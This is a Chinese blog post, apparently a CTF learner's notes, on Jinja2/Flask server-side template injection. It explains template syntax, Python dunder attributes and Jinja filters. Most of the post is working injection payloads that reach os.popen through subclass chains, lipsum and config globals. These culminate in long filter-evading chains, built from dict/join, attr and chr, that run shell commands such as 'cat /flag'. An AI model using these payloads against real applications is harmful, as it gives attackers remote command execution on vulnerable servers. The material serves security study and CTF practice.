@@ -1,0 +1,120 @@
+{
+  "title": "SSTI再出发",
+  "date": "2025-03-09T20:33:25+08:00",
+  "lastmod": "2025-05-26T12:24:35+08:00",
+  "draft": false,
+  "url": "/2025/03/09/ssti再出发/",
+  "wordpress_id": 360,
+  "wordpress_source": "https://sun1028.top/2025/03/09/ssti%e5%86%8d%e5%87%ba%e5%8f%91/",
+  "description": "声明：本篇记的可能会比较混乱 官方对于模版的介绍 {% … %} 可以用来声明变量，当然也可以用于循环语句 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<p class="wp-block-paragraph">声明：本篇记的可能会比较混乱</p>
+<h1 class="wp-block-heading">官方对于模版的介绍</h1>
+<pre class="wp-block-preformatted">{% ... %} 可以用来声明变量，当然也可以用于循环语句和条件语句<br/>​<br/>{{ ... }} 用于将表达式打印到模板输出<br/>​<br/>{# ... #} 表示未包含在模板输出中的注释<br/>​<br/>#  ... # 和{%%}相同的效果<br/>​</pre>
+<p class="wp-block-paragraph">同时除了标准的python语法使用点<code>（.）</code>外，还可以使用中括号<code>（[]）</code>来访问变量的属性</p>
+<pre class="wp-block-preformatted">{{"".__class__}}<br/>{{""['__classs__']}}</pre>
+<p class="wp-block-paragraph">如果过滤了点，就可以用<code>[]</code>；来绕过</p>
+<p class="wp-block-paragraph">如果想要调用字典中的键值的话，其实本质就是调用了<code>__getitem__</code>魔术方法</p>
+<pre class="wp-block-preformatted">__class__用来查看变量所属的类<br/>​<br/>__bases__用来查看类的基类，就是父类（或者__base__）<br/>​<br/>__mro__：显示类和基类<br/>​<br/>__subclasses__()：查看当前类的子类<br/>​<br/>__getitem__：对数组字典的内容提取<br/>​<br/>__init__  : 初始化类，返回的类型是function<br/>​<br/>__globals__:查看全局变量，有哪些可用的函数方法等，然后再搜索popen，eval等<br/>​<br/>__builtins__:提供对Python的所有"内置"标识符的直接访问,即先加载内嵌函数再调用<br/>​<br/>__import__   ： 动态加载类和函数，用于导入模块，经常用于导入os模块（例如__import__('os').popen('ls').read()）<br/>​<br/>url_for ：flask的方法，可以用于得到__builtins__<br/>​<br/>lipsum ：flask的一个方法，可以用于得到__builtins__，而且lipsum.__globals__含有os模块：{{lipsum.__globals__['os'].popen('ls').read()}}<br/>​<br/>config：当前application的所有配置。<br/>​<br/>popen():执行一个 shell 以运行命令来开启一个进程<br/>​<br/>request.args.key：获取get传入的key的值<br/>​<br/>__init__.__globals__可以获得类中所有的变量以及方法</pre>
+<h3 class="wp-block-heading">这边附上一张表</h3>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/03/image-20250309163503541-892x1024.png"><img alt="" class="wp-image-361" data-original="/wp-content/uploads/2025/03/image-20250309163503541-892x1024.png" decoding="async" height="1024" loading="lazy" sizes="auto, (max-width: 892px) 100vw, 892px" src="/wp-content/uploads/2025/03/image-20250309163503541-892x1024.png" width="892"/></div></figure>
+<pre class="wp-block-preformatted">{{url_for.__globals__['__builtins__']}}<br/>{{url_for.__globals__.__getitem__('__builtins__')}}<br/>{{url_for.__globals__.pop('__builtins__')}}<br/>{{url_for.__globals__.get('__builtins__')}}<br/>{{url_for.__globals__.setdefault('__builtins__')}}<br/>本身字典中就自带了一些方法<br/>pop(key[,default])<br/>参数<br/>key: 要删除的键值<br/>default: 如果没有 key，返回 default 值<br/>删除字典给定键 key 所对应的值，返回值为被删除的值。key值必须给出。 否则，返回default值。<br/>​</pre>
+<p class="wp-block-paragraph">在调用对象的方法的原理，其实就是调用了魔术方法<code>__getattribute__</code></p>
+<pre class="wp-block-preformatted">"".__class__<br/>"".__getattribute__("__class__")<br/>​</pre>
+<h1 class="wp-block-heading">绕过方法</h1>
+<h3 class="wp-block-heading">拼接法</h3>
+<pre class="wp-block-preformatted">"clas"+"s"-&gt;"cla""ss"<br/>""["__cla""ss__"]<br/>"".__getattribute__("__cla""ss__")<br/>""["__ssalc__"][::-1]<br/>"".__getattribute__("__ssalc__"[::-1])</pre>
+<h3 class="wp-block-heading">也可以利用切片，反转</h3>
+<pre class="wp-block-preformatted">""["__cla""ss__"]<br/>"".__getattribute__("__cla""ss__")<br/>""["__ssalc__"][::-1]<br/>"".__getattribute__("__ssalc__"[::-1])（这个我测试是可以的）但是另一个测试不出来</pre>
+<h3 class="wp-block-heading">如果过滤了{{}}</h3>
+<p class="wp-block-paragraph">可以尝试使用{%%}绕过，若要回显在里面加一个print即可</p>
+<pre class="wp-block-preformatted">{%print("".__class__)%}</pre>
+<p class="wp-block-paragraph">有时也会出现索引值被过滤的情况</p>
+<p class="wp-block-paragraph">比如我们要找的<code>os._wrap_close</code>索引值在132的话，但是132被过滤了，可以试试找找其他的<code>[135-1-1]</code>这样也可以达到绕过的目的</p>
+<h3 class="wp-block-heading">利用getitem()绕过<code>[]</code>过滤</h3>
+<p class="wp-block-paragraph">其是python的一个魔术方法，对字典使用时传入字符串，返回字典对应的值，当对列表使用时传入整数返回列表对应索引的值</p>
+<pre class="wp-block-preformatted">__getitem__(117)代替[117]</pre>
+<h3 class="wp-block-heading">利用request方法绕过</h3>
+<p class="wp-block-paragraph">request在flask中可以访问对于HTTP请求的所有信息，此处并非是python中的，而是指flask内部的函数</p>
+<pre class="wp-block-preformatted">request.args.key  #获取get传入的key的值<br/>​<br/>request.form.key  #获取post传入参数(Content-Type:applicaation/x-www-form-urlencoded或multipart/form-data)<br/>​<br/>reguest.values.key  #获取所有参数，如果get和post有同一个参数，post的参数会覆盖get<br/>​<br/>request.cookies.key  #获取cookies传入参数<br/>​<br/>request.headers.key  #获取请求头请求参数<br/>​<br/>request.data  #获取post传入参数(Content-Type:a/b)<br/>​<br/>request.json  #获取post传入json参数 (Content-Type: application/json)<br/>​</pre>
+<h2 class="wp-block-heading">绕过方法的利用</h2>
+<pre class="wp-block-preformatted">lipsum.__globals__ 中包含os模块<br/>config.__init__.__globals__ 中也包含os模块</pre>
+<p class="wp-block-paragraph">过滤了单引号</p>
+<pre class="wp-block-preformatted">?name={{[].__class__.__base__.__subclasses__()[132].__init__.__globals__['popen']}}<br/>这样传肯定是不行的<br/>所以就利用到request方法绕过<br/>?name={{[].__class__.__base__.__subclasses__()[132].__init__.__globals__[request.args.a]}}&amp;a=popen</pre>
+<p class="wp-block-paragraph">更难一些也过滤掉了args，介绍两种绕过方式</p>
+<pre class="wp-block-preformatted">可以利用内置函数chr()进行拼接命令chr(ascii值)，返回就可以做到拼接哩<br/>另一种方法就是利用其他的参数，比如request.values.参数名<br/>如：<br/>?name={%set%20char=config.__class__.__init__.__globals__.__builtins__.chr%}{{[].__class__.__base__.__subclasses__()[132].__init__.__globals__.popen(char(99)%2bchar(97)%2bchar(116)%2bchar(32)%2bchar(47)%2bchar(102)%2bchar(108)%2bchar(97)%2bchar(103)).read()}}<br/>​<br/>?name={{[].__class__.__base__.__subclasses__()[132].__init__.__globals__.popen(request.values.a).read()}}&amp;a=cat /flag<br/>​</pre>
+<p class="wp-block-paragraph">如果再加过滤一个中括号呢？那就可以利用上面说过的<code>__getitem__</code>方法进行绕过</p>
+<pre class="wp-block-preformatted">?name={{().__class__.__mro__.__getitem__(1).__subclasses__().__getitem__(132).__init__.__globals__.__getitem__(request.values.a)(request.values.b).read()}}&amp;a=popen&amp;b=ls /<br/>​</pre>
+<p class="wp-block-paragraph">若是在加一个，将下划线也绕过<code>_</code>我们继续进行绕过</p>
+<p class="wp-block-paragraph">下划线绕过意味着我们没办法直接使用带有下划线的方法了，但是我们可以使用attr(request.values.参数)的方法获取</p>
+<p class="wp-block-paragraph">这边就又有一个新的知识点了，没错就是<code>过滤器</code></p>
+<h3 class="wp-block-heading">过滤器介绍</h3>
+<p class="wp-block-paragraph">先记录几个比较实用的</p>
+<h4 class="wp-block-heading">attr</h4>
+<p class="wp-block-paragraph">原文</p>
+<pre class="wp-block-preformatted">Get an attribute of an object. foo|attr("bar") works like foo.bar just that always an attribute is returned and <br/>items are not looked up.</pre>
+<p class="wp-block-paragraph">即attr用于获取变量</p>
+<pre class="wp-block-preformatted">""|attr("__class__")<br/>相当于<br/>"".__class__<br/>所以这样就可以用来绕过下划线了<br/>其实在点和中括号都被过滤的情况下用也很不错的</pre>
+<h4 class="wp-block-heading">format</h4>
+<pre class="wp-block-preformatted">Apply the given values to a printf-style format string, like string % values.</pre>
+<p class="wp-block-paragraph">作用就是：用于格式化字符串。它允许你通过占位符将变量的值插入到字符串中，从而创建格式化的输出</p>
+<pre class="wp-block-preformatted">用法：<br/>{ "%s, %s!"|format(greeting, name) }}<br/>"%c%c%c%c%c%c%c%c%c"|format(95,95,99,108,97,115,115,95,95)=='__class__'<br/>""["%c%c%c%c%c%c%c%c%c"|format(95,95,99,108,97,115,115,95,95)]<br/>​</pre>
+<h4 class="wp-block-heading"><strong>first last random</strong></h4>
+<p class="wp-block-paragraph">这个没太懂有什么用处</p>
+<pre class="wp-block-preformatted">"".__class__.__mro__|last()<br/>相当于<br/>"".__class__.__mro__[-1]<br/>​</pre>
+<h4 class="wp-block-heading">string</h4>
+<pre class="wp-block-preformatted">功能类似于python内置函数 str<br/>有了这个的话我们可以把显示到浏览器中的值全部转换为字符串再通过下标引用，就可以构造出一些字符了，再通过拼接就能构成特定的字符串</pre>
+<pre class="wp-block-preformatted">().__class__   出来的是&lt;class 'tuple'&gt;<br/>(().__class__|string)[0] 出来的是&lt;<br/>感觉用法很麻烦，不太知道这种构造的字符怎么使用</pre>
+<h4 class="wp-block-heading">join</h4>
+<p class="wp-block-paragraph">相当于多了一种字符串拼接的方法</p>
+<pre class="wp-block-preformatted">{{ users|join(', ', attribute='username') }}</pre>
+<pre class="wp-block-preformatted">""[['__clas','s__']|join] 或者 ""[('__clas','s__')|join]<br/>相当于<br/>""["__class__"]<br/>​</pre>
+<h4 class="wp-block-heading">lower</h4>
+<pre class="wp-block-preformatted">转换成小写<br/>""["__CLASS__"|lower]</pre>
+<h4 class="wp-block-heading"><strong>replace reverse</strong></h4>
+<p class="wp-block-paragraph">会替换和反转还原我们要用的字符串</p>
+<pre class="wp-block-preformatted">"__claee__"|replace("ee","ss") 构造出字符串 "__class__"<br/>"__ssalc__"|reverse 构造出 "__class__"</pre>
+<h4 class="wp-block-heading"><strong>select unique</strong></h4>
+<pre class="wp-block-preformatted">通过对每个对象应用测试并仅选择测试成功的对象来筛选对象序列。<br/>如果没有指定测试，则每个对象都将被计算为布尔值</pre>
+<p class="wp-block-paragraph">一看没有什么用，但是结合其他过滤器一起使用，又多了一个拼接字符串的方法</p>
+<pre class="wp-block-preformatted">(()|select|string)[24]~<br/>(()|select|string)[24]~<br/>(()|select|string)[15]~<br/>(()|select|string)[20]~<br/>(()|select|string)[6]~<br/>(()|select|string)[18]~<br/>(()|select|string)[18]~<br/>(()|select|string)[24]~<br/>(()|select|string)[24]<br/>​<br/>得到字符串"__class__"<br/>就是有点繁琐了</pre>
+<h4 class="wp-block-heading">list</h4>
+<p class="wp-block-paragraph">转换成列表，看着还是得配合其他过滤器使用</p>
+<pre class="wp-block-preformatted">(()|select|string|list).pop(0)</pre>
+<p class="wp-block-paragraph">感觉过滤器好多好多，官方文档还记录了好多好多</p>
+<p class="wp-block-paragraph">附上一个小总结</p>
+<pre class="wp-block-preformatted">length(): 获取一个序列或者字典的长度并将其返回<br/>​<br/>int(): 将值转换为int类型;<br/>​<br/>float():  将值转换为float类型<br/>​<br/>lower():  将字符串转换为小写<br/>​<br/>upper():  将字符串转换为大写<br/>​<br/>reverse():  反转字符串;<br/>​<br/>replace(value,old,new):  将value中的old替换为new<br/>​<br/>list():  将变量转换为列表类型，<br/>​<br/>string():  将变量转换成字符串类型<br/>​<br/>join():  将一个序列中的参数值拼接成字符串,通常配合dict()混合绕过<br/>​<br/>attr():  获取对象的属性</pre>
+<h3 class="wp-block-heading">回归原来的过滤利用</h3>
+<p class="wp-block-paragraph">中括号、args、下划线、单双引号、双大括号都被过滤，过滤器使用</p>
+<pre class="wp-block-preformatted">?name={{()|attr(request.values.a)}}&amp;a=__class__<br/>​<br/>?name={{()|attr(request.values.a)|attr(request.values.b)}}&amp;a=__class__&amp;b=__base__<br/>​<br/>​<br/>?name={%print (lipsum|attr(request.values.a)).get(request.values.b).popen(request.values.c).read()%}&amp;a=__globals__&amp;b=os&amp;c=cat /flag<br/>​</pre>
+<p class="wp-block-paragraph">继续加buff，os也给过滤掉</p>
+<p class="wp-block-paragraph">可以用<code>lipsum</code>作为辅助，其是一个flask的函数方法，大致用法</p>
+<pre class="wp-block-preformatted"> lipsum(n=5, html=True, min=20, max=100):在模板中生成 lorem ipsum 乱数假文。默认会生成 5 段 HTML ，每段在 20 到 100 词之间。用来测试</pre>
+<p class="wp-block-paragraph">但是我们可以通过这个方法来获得shell命令的子类以及方法</p>
+<p class="wp-block-paragraph">介绍另一种方法去获取<code>os</code>模块</p>
+<pre class="wp-block-preformatted">?name={{lipsum|attr(request.values.a)|attr(request.values.b)(request.values.c)}}&amp;a=__globals__&amp;b=__getitem__&amp;c=os<br/>​<br/>?name={{(lipsum|attr(request.values.a)).get(request.values.b)}}&amp;a=__globals__&amp;b=os（这个是利用get方法，也可以使用getitem方法）<br/>​<br/>?name={{lipsum|attr(request.values.a)|attr(request.values.b)(request.values.c)|attr(request.values.d)}}&amp;a=__globals__&amp;b=__getitem__&amp;c=os&amp;d=popen</pre>
+<p class="wp-block-paragraph">加大难度</p>
+<p class="wp-block-paragraph">中括号、args、下划线、单双引号、os、request、花括号都被过滤</p>
+<p class="wp-block-paragraph">可以使用</p>
+<pre class="wp-block-preformatted">{%%}来判断是否有回显<br/>这时候就用到那个字符串拼接的过滤器了，去list中去找我们要用的字符串比如下划线_<br/>?name={%print lipsum|string|list%}<br/>就一直结合原来我们要用方法，有字典了，考虑如何获取索引值，那就利用pop()方法<br/>即通过传入列表元素的索引值将列表中的该元素删除并返回该元素的值（pop方法的解释）<br/>?name={%set pop=dict(po=a,p=b)|join%}<br/>{%set sun=(lipsum|string|list)|attr(pop)(24)%}<br/>{%print sun%}（具体索引可能会不同的）<br/>后面拼接一下<br/>?name={%set pop=dict(po=a,p=b)|join%}<br/>{%set sun=(lipsum|string|list)|attr(pop)(24)%}<br/>{%set globals=dict(globals=a)|join%}<br/>{%print (sun,sun,globals,sun,sun)|join%}<br/>就能获取到`__globals__`<br/>然后方法相同去寻找到os，还得找get，还有popen这些字符串，`__builtins__`也要进行拼接获取<br/>最后还有chr函数也得获取<br/>?name={%set pop=dict(po=a,p=b)|join%}<br/>{%set sun=(lipsum|string|list)|attr(pop)(24)%}<br/>{%set globals=(sun,sun,dict(globals=a)|join,sun,sun)|join%}<br/>{%set get=dict(get=a)|join%}<br/>{%set builtins=(sun,sun,dict(builtins=a)|join,sun,sun)|join%}<br/>{%set ch=dict(chr=a)|join%}<br/>{%set char=(lipsum|attr(globals))|attr(get)(builtins)|attr(get)(ch)%}<br/>{%print char%}<br/>最后的最后就是拼接shell命令<br/>?name={%set pop=dict(po=a,p=b)|join%}<br/>{%set sun=(lipsum|string|list)|attr(pop)(24)%}<br/>{%set globals=(sun,sun,dict(globals=a)|join,sun,sun)|join%}<br/>{%set get=dict(get=a)|join%}<br/>{%set builtins=(sun,sun,dict(builtins=a)|join,sun,sun)|join%}<br/>{%set ch=dict(chr=a)|join%}<br/>{%set char=(lipsum|attr(globals))|attr(get)(builtins)|attr(get)(ch)%}<br/>{%set command=char(99)%2bchar(97)%2bchar(116)%2bchar(32)%2bchar(47)%2bchar(102)%2bchar(108)%2bchar(97)%2bchar(103)%}<br/>{%print command%}（这个是找的拼接后的cat /flag）<br/>最后返回还需要read()返回，所以我们还要找到read<br/>?name={%set read=dict(read=a)|join%}<br/>{%print read%}<br/>最后的最后的最后，拼接所有要用的<br/>?name={%set pop=dict(po=a,p=b)|join%}<br/>{%set xiahuaxian=(lipsum|string|list)|attr(pop)(24)%}<br/>{%set globals=(xiahuaxian,xiahuaxian,dict(globals=a)|join,xiahuaxian,xiahuaxian)|join%}<br/>{%set get=dict(get=a)|join%}<br/>{%set shell=dict(o=a,s=b)|join%}<br/>{%set popen=dict(popen=a)|join%}<br/>{%set builtins=(xiahuaxian,xiahuaxian,dict(builtins=a)|join,xiahuaxian,xiahuaxian)|join%}<br/>{%set ch=dict(ch=a,r=b)|join%}<br/>{%set char=(lipsum|attr(globals))|attr(get)(builtins)|attr(get)(ch)%}<br/>{%set command=char(99)%2bchar(97)%2bchar(116)%2bchar(32)%2bchar(47)%2bchar(102)%2bchar(108)%2bchar(97)%2bchar(103)%}<br/>{%set read=dict(read=a)|join%}<br/>{%set result=(lipsum|attr(globals))|attr(get)(shell)|attr(popen)(command)|attr(read)()%}<br/>{%print result%}<br/>解释一下<br/>?name=<br/> 获取pop字段以便使用pop函数<br/>{%set pop=dict(po=a,p=b)|join%} <br/> 获取下划线，以便拼接__globals__和__builtins__<br/>{%set sun=(lipsum|string|list)|attr(pop)(24)%}<br/> 获取__globals__<br/>{%set globals=(sun,sun,dict(globals=a)|join,sun,sun)|join%}<br/> 获取get字段，以便使用get函数<br/>{%set get=dict(get=a)|join%}<br/> 获取os字段，以便获取os模块<br/>{%set shell=dict(o=a,s=b)|join%}<br/> 获取popen字段，以便使用popen函数<br/>{%set popen=dict(popen=a)|join%}<br/> 获取__builtins__以便获取chr函数<br/>{%set builtins=(sun,sun,dict(builtins=a)|join,sun,sun)|join%}<br/> 获取chr字段，以便获取chr函数<br/>{%set ch=dict(ch=a,r=b)|join%}<br/> 获取chr函数，以便拼接shell命令<br/>{%set char=(lipsum|attr(globals))|attr(get)(builtins)|attr(get)(ch)%}<br/> 拼接shell命令，以便获取flag<br/>{%set command=char(99)%2bchar(97)%2bchar(116)%2bchar(32)%2bchar(47)%2bchar(102)%2bchar(108)%2bchar(97)%2bchar(103)%}<br/> 获取read字段，以便使用read函数读取命令执行的结果<br/>{%set read=dict(read=a)|join%}<br/> 将命令执行结果存放在result中<br/>{%set result=(lipsum|attr(globals))|attr(get)(shell)|attr(popen)(command)|attr(read)()%}<br/> 输出命令执行结果<br/>{%print result%}</pre>
+<p class="wp-block-paragraph">讲一下原理</p>
+<pre class="wp-block-preformatted">lipsum|attr()<br/>lipsum是flask的一个方法，lipsum|attr(“__globals__”) 就相当于 lipsum.__globals__<br/>()|join<br/>()|join方法，可以将小括号里的内容进行拼接起来。例如：(1,2,3)|join 就可以打印出123<br/>dict()|join<br/>dict就是一个字段，而dict()|join，就是将该字典的key值进行拼接，例如：dict(a=1,b=2)|join 的输出结果就是ab<br/>lipsum|string|list<br/>上边已经说过，lipsum是flask的一个方法，lipsum|string就是一串介绍lipsum的字符串，而lipsum|string|list就是将lipsum|string生成的字符串以列表的形式进行展示，这样该字符串的每个字符都是该列表的元素，我们就可以使用索引值来获取该列表我们需要的字符了，?name={%print lipsum|string|list%}</pre>
+<p class="wp-block-paragraph">若是讲数字也给绕过了，就需要多用一个东西，以便我们获得数字</p>
+<pre class="wp-block-preformatted">dict()|join|count 或者 dict()|join|length<br/>dict()|join是将字典中的key值进行拼接，那dict()|join|count就是得到key值后得到字符串的长度<br/>?name={%set a=dict(aaaa=b)|join|length%}{%print a%}</pre>
+<p class="wp-block-paragraph">最后如果连print也给过滤了</p>
+<p class="wp-block-paragraph">也就是属于无回显了嘛，那就是得修改一下构造的命令，也就是数据外带吧，可以用curl和连接vps这样的方法，只是构造拼接太麻烦了</p>
+<p class="wp-block-paragraph">还有一些其他的绕过，比如：</p>
+<p class="wp-block-paragraph">大小写绕过</p>
+<pre class="wp-block-preformatted">""["__CLASS__".lower()]<br/>前提是过滤的只是小写</pre>
+<p class="wp-block-paragraph">在jinja2中可以进行拼接</p>
+<pre class="wp-block-preformatted">{%set a='__cla' %}{%set b='ss__'%}{{""[a~b]}}<br/>set 主要用于在模板中定义变量</pre>
+<p class="wp-block-paragraph">编码绕过</p>
+<pre class="wp-block-preformatted">"__class__"=="\x5f\x5fclass\x5f\x5f"=="\x5f\x5f\x63\x6c\x61\x73\x73\x5f\x5f"<br/>对于python2的话，还可以利用base64进行绕过<br/>"__class__"==("X19jbGFzc19f").decode("base64")<br/>利用ascii码也可以，但是我自己没打通<br/>"{0:c}".format(97)='a'<br/>"{0:c}{1:c}{2:c}{3:c}{4:c}{5:c}{6:c}{7:c}{8:c}".format(95,95,99,108,97,115,115,95,95)='__class__'<br/>十六进制编码绕过也可以<br/>{{()[“\x5f\x5fclass\x5f\x5f”][“\x5f\x5finit\x5f\x5f”][“\x5f\x5fglobals\x5f\x5f”][“os”].popen(“ls”).read()}}<br/>利用unicode绕过也可以</pre>
+<h2 class="wp-block-heading">总结</h2>
+<p class="wp-block-paragraph">关于ssti绕过的就先总结这么多吧，还是得多加练习，而且大部分都是基于flask和jinja的，但是payload都大差不差吧</p>
+
